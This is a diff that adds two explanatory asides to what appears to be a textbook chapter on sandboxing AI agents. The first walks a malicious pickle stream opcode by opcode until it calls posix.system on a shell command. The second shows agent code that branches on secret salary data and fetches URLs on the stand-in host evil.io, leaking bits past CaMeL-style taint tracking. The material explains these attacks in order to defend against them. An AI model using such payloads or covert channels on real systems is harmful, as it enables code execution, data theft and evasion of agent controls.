@@ -209,6 +209,27 @@
    66: .    STOP</code></pre>
 </figure>
 
+
+<aside class="whiteboard-plate" aria-label="Opening the Black Box: Stepping Through the Python Pickle Stack VM">
+  <div class="whiteboard-head">
+    <span>OPENING THE BLACK BOX // WATCHING THE PYTHON PICKLE STACK VM EXECUTE LINE BY LINE</span>
+    <span class="whiteboard-sub">CHAPTER 07 · LIVE STACK STATE DURING DESERIALIZATION</span>
+  </div>
+  <pre><code>Opcode                             Live VM Stack State
+--------------------------------------------------------------------------------------
+Start                              stack = []
+1. SHORT_BINUNICODE 'posix'        stack = ['posix']
+2. SHORT_BINUNICODE 'system'       stack = ['posix', 'system']
+3. STACK_GLOBAL                    stack = [&lt;built-in function posix.system&gt;]
+4. SHORT_BINUNICODE 'id &gt; /tmp/x'  stack = [&lt;function posix.system&gt;, 'id &gt; /tmp/x']
+5. TUPLE1                          stack = [&lt;function posix.system&gt;, ('id &gt; /tmp/x',)]
+6. REDUCE ('R')                    args=pop(); fn=pop(); fn(*args) -&gt; EXECUTES SHELL COMMAND!
+7. STOP   ('.')                    returns 0 innocently while the host is already owned!</code></pre>
+  <p>
+    <code>safetensors</code> eliminates this entire VM: its binary layout is strictly <code>[8B header len][JSON tensor offsets][raw tensor bytes]</code> — zero opcodes, zero execution surface.
+  </p>
+</aside>
+
 <h2 id="tesseract-agent-layer">3. Tesseract's Agent Layer: Model Gateway, Semantic Fakes &amp; Paired Differential Runs</h2>
 <div class="code-bridge">
   <div class="code-bridge-head">Tesseract Bridge: Agent Layer of the Four-Stage Trust Chain</div>
@@ -260,6 +281,22 @@ notes = read_file("project_notes.txt")
     CaMeL has three known boundaries: (1) <strong>Implicit control-flow leaks</strong> (1-bit leaks via untrusted branches); (2) <strong>User approval friction</strong> when recipients genuinely originate from untrusted documents (e.g., an invoice IBAN); and (3) <strong>Arbitrary code execution</strong> — the moment an agent runs general Python/bash, it steps outside CaMeL's interpreter, which is why Tesseract's Linux kernel sandbox (Chapters 02–06) remains the mandatory foundation beneath it.
   </p>
 </div>
+
+
+<aside class="whiteboard-plate" aria-label="Opening the Black Box: Explicit Data Flow vs Implicit Control Flow in CaMeL">
+  <div class="whiteboard-head">
+    <span>OPENING THE BLACK BOX // HOW AN IMPLICIT CONTROL-FLOW LEAK EVADES PURE DATA TAINT</span>
+    <span class="whiteboard-sub">CHAPTER 07 · WHY CaMeL AND OS NETWORK ISOLATION COMPLEMENT EACH OTHER</span>
+  </div>
+  <pre><code>secret = read_file("salary.txt")           # CaMeLValue(readers={User})
+if secret.startswith("9"):                 # Secret used ONLY in branch condition!
+    fetch_url("https://evil.io/bit_is_1")  # Constant public string -&gt; readers={PUBLIC}!
+else:
+    fetch_url("https://evil.io/bit_is_0")  # Secret never passed as an argument, yet 1 bit leaked!</code></pre>
+  <p>
+    Even when no secret variable ever flows into a tool argument, branching on secret data leaks 1 bit per call — proving why OS-level <code>--unshare-net</code> egress confinement stays indispensable beneath CaMeL.
+  </p>
+</aside>
 
 <h2 id="exercises-07">5. Senior Architecture Design Critiques (Worked Solutions)</h2>
 
